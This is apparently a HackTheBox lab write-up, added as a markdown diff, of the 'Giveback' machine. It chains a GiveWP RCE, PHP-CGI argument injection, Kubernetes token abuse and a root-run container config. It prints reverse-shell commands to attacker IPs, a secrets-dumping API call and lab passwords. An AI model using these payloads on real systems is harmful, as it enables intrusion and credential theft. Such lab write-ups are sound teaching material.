@@ -1,0 +1,184 @@
+---
+title: "Giveback Writeup"
+summary: "Multi-pod WordPress/Kubernetes compromise via GiveWP RCE, PHP-CGI argument injection, kube token abuse, and container tooling misconfig."
+publishedAt: "2025-11-03"
+tag: "HackTheBox"
+---
+
+This machine is a superb, multi-layered, and modern infrastructure challenge. Its difficulty and realism don't come from a single, complex vulnerability but from its **chained attack path**. It also involved a lot of pivoting.
+
+# Enumeration
+
+As usual the output of the `nmap` scan:
+
+```bash
+Nmap scan report for giveback.htb (10.10.11.94)
+Host is up (0.86s latency).
+Not shown: 998 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.9p1 Ubuntu 3ubuntu0.13 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   256 66f89c58f4b859bdcdec9224c3978e9e (ECDSA)
+|_  256 96318a821a659f0aa26cff4d447cd394 (ED25519)
+80/tcp open  http    nginx 1.28.0
+|_http-server-header: nginx 1.28.0
+|_http-generator: WordPress 6.8.1
+|_http-title: GIVING BACK IS WHAT MATTERS MOST &#8211; OBVI
+| http-robots.txt: 1 disallowed entry 
+|_/wp-admin/
+```
+
+We can see that we are dealing with a WordPress application, so we should be looking for vulnerable versions for used plugins. Let’s first see what’s on the website.
+
+![Landing](/images/projects/giveback/image.png)
+
+![Note](/images/projects/giveback/image%201.png)
+
+We can see that it’s a donation platform. And on the second picture we can see that the admin left a note, and we can understand that the application is still in production.
+
+> 💡 Info: We can see in the note that the admin mentions `EKS` which stands for Amazon Elastic Kubernetes Service which is a managed Kubernetes service from Amazon Web Services that simplifies deployment and it runs on AWS.
+
+# Foothold
+
+After further enumerating the plugins that were available on the WordPress app, I tried enumerating different directories using `wpscan` tool and I found out that the directory where donations were being handled which is `/donations/the-things-we-need/` has a vulnerable plugin which was `GiveWP v3.14.0`.
+
+We can check this also from the HTML source code of the page:
+
+```bash
+var give_global_vars = { ... "give_version":"3.14.0" ... }
+```
+
+## WordPress pod
+
+https://github.com/EQSTLab/CVE-2024-5932?tab=readme-ov-file
+
+I did a quick search of the known vulnerabilities for that version and managed to get a reverse shell on the docker container where the WordPress application was running. I used the following command to do so:
+
+```bash
+python CVE-2024-5932-rce.py -u "http://giveback.htb/donations/the-things-we-need" -c 'bash -c "/bin/bash -i >& /dev/tcp/IP/PORT 0>&1"'
+```
+
+![WP shell](/images/projects/giveback/image%202.png)
+
+These were all the environmental variables for the WordPress pod which dumped all the docker’s secrets (abridged):
+
+```bash
+BETA_VINO_WP_MARIADB_SERVICE_PORT=3306
+...
+WORDPRESS_PASSWORD=O8F7KR5zGi
+...
+```
+
+Unfortunately this pod didn’t have the `/var/run/secrets/kubernetes.io` directory, meaning I don’t yet have the token for the `K8s API` to potentially dump ssh creds. Let’s see what we can do in this particular docker.
+
+Let’s take a look at the env variables one more time, we can see that there is another service/pod running.
+
+```bash
+LEGACY_INTRANET_SERVICE_PORT_5000_TCP=tcp://10.43.2.241:5000
+...
+LEGACY_INTRANET_SERVICE_SERVICE_PORT_HTTP=5000
+```
+
+I port forwarded the service using chisel.
+
+```bash
+./chisel client 10.10.16.160:9001 R:5000:10.43.2.241:5000
+```
+
+```bash
+chisel server -p 9001 --reverse
+```
+
+This is what I found on the forwarded HTTP port.
+
+![Legacy note](/images/projects/giveback/image%203.png)
+
+Most of the links present here either returned a 404 status (since the app is still in production as mentioned before) or 403. I couldn’t read the `/phpinfo.php` file but what caught my attention was the developer note left here as well as the legacy notice at the top.
+
+After a quick search about `PHP-CGI` (Common Gateway Interface) it turned out that it’s a binary that runs php code, basically a “php interpreter” used to execute the app’s php code.
+
+## The CMS pod
+
+I searched online for vulnerabilities related to PHP-CGI, and found out that it was vulnerable to Argument Injection in [CVE-2024-4577](https://beaglesecurity.com/blog/article/php-cgi-argument-injection.html). This vulnerability was only present for windows systems and considering the note left by the developer we can say that we identified the correct CVE.
+
+I tried this request to confirm the RCE and get the php version (payload described in [No Way, PHP Strikes Again!](https://labs.watchtowr.com/no-way-php-strikes-again-cve-2024-4577/)).
+
+![php-cgi RCE](/images/projects/giveback/image%204.png)
+
+We can clearly see that the RCE worked and we got the php version and as expected it’s vulnerable to the CVE we’re trying. This was the payload that got me a reverse shell on the CMS pod.
+
+```bash
+curl "http://127.0.0.1:5000/cgi-bin/php-cgi?%ADd+allow_url_include%3D1+%ADd+auto_prepend_file%3Dphp://input" -d "nc 10.10.16.160 4444 -e sh"
+```
+
+After getting the shell we can navigate to the `/var/run/kubernetes.io` and get the token and then use it to connect to the `Kubernetes API Server` which we found the IP and port earlier in the env variables `KUBERNETES_PORT_443_TCP=tcp://10.43.0.1:443`.
+
+```bash
+php -r '$token = "<TOKEN>"; $ctx = stream_context_create(["ssl"=>["verify_peer"=>false,"verify_peer_name"=>false],"http"=>["header"=>"Authorization: Bearer " . $token]]); echo file_get_contents("https://10.43.0.1:443/api/v1/namespaces/default/secrets", false, $ctx);'
+```
+
+We’re left with everything!
+
+```bash
+"MASTERPASS": "U3FSSmNCUG15bVlabkFCaU5xUks1VkU1c092eThpZw=="
+```
+
+# User
+
+The output was very long so I just selected the part that we’ll be using. The server held a lot of usernames that were distracting, but this is the one that we saw before in the WordPress application and it’s likely that it’s the right user. The naming convention for Kubernetes is the following `user-secret-[USERNAME]`. The password was base64 encoded also; we have to decode it first and finally connect using ssh and the credentials that we found.
+
+![SSH login](/images/projects/giveback/image%205.png)
+
+# Root
+
+Let’s run `sudo -l` first to see if we can run anything with sudo privileges.
+
+![sudo output](/images/projects/giveback/image%206.png)
+
+Interesting, let’s see what’s up with the binary that we found.
+
+![binary prompt](/images/projects/giveback/image%207.png)
+
+The binary asks for a password, and I’ve seen that the author talked about a `password-reuse` vulnerability for this binary in HackTheBox discord.
+
+I tried all the passwords that I found on Kubernetes secrets file and the password that worked was the `mariadb-password` one.
+
+![password accepted](/images/projects/giveback/image%208.png)
+
+If we run the binary with that password we can see what the binary is, it turned out that it’s used for maintaining the docker containers (at least that is what I know for now).
+
+The version of the binary:
+
+```bash
+cat << EOF > config.json
+{
+  "ociVersion": "1.0.2",
+  "process": {
+    "user": {"uid": 0, "gid": 0},
+    "args": ["/bin/cat", "/root/root.txt"],
+    "cwd": "/",
+    "env": ["PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"],
+    "terminal": false
+  },
+  "root": {"path": "rootfs"},
+  "mounts": [
+    {"destination": "/proc", "type": "proc", "source": "proc"},
+    {"destination": "/dev", "type": "tmpfs", "source": "tmpfs", "options": ["nosuid","strictatime","mode=755","size=65536k"]},
+    {"destination": "/bin", "type": "bind", "source": "/bin", "options": ["bind","ro"]},
+    {"destination": "/lib", "type": "bind", "source": "/lib", "options": ["bind","ro"]},
+    {"destination": "/lib64", "type": "bind", "source": "/lib64", "options": ["bind","ro"]},
+    {"destination": "/root", "type": "bind", "source": "/root", "options": ["bind","ro"]},
+    {"destination": "/usr", "type": "bind", "source": "/usr", "options": ["bind","ro"]}
+  ],
+  "linux": {
+    "namespaces": [
+      {"type": "pid"},
+      {"type": "network"},
+      {"type": "ipc"},
+      {"type": "uts"},
+      {"type": "mount"}
+    ]
+  }
+}
+EOF
+```
